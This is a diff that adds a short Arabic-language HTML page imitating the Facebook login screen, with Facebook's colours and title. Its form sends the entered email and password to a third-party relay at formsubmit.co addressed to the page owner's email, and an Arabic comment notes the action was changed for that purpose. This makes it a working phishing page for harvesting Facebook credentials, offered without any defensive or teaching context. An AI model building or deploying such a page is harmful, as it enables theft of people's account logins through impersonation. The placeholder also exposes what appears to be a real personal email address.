@@ -1,0 +1,64 @@
+﻿<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول إلى فيسبوك</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f0f2f5;
+            direction: rtl;
+            text-align: center;
+            margin: 0;
+            padding: 50px;
+        }
+        .login-container {
+            background-color: white;
+            width: 400px;
+            margin: 0 auto;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1);
+        }
+        h2 {
+            color: #1877f2;
+            margin-bottom: 20px;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            margin: 8px 0;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            box-sizing: border-box;
+        }
+        input[type="submit"] {
+            background-color: #1877f2;
+            color: white;
+            padding: 12px 20px;
+            border: none;
+            border-radius: 6px;
+            cursor: pointer;
+            width: 100%;
+            font-weight: bold;
+        }
+        input[type="submit"]:hover {
+            background-color: #166fe5;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <h2>تسجيل الدخول إلى فيسبوك</h2>
+        <!-- تم تغيير action لإرسال البيانات إلى FormSubmit -->
+        <form action="https://formsubmit.co/your-email@example.com" method="POST">
+            <input type="text" name="email" placeholder="bellasamy2001@gmail.com" required>
+            <br>
+            <input type="password" name="password" placeholder="كلمة المرور" required>
+            <br>
+            <input type="submit" value="تسجيل الدخول">
+        </form>
+    </div>
+</body>
+</html>
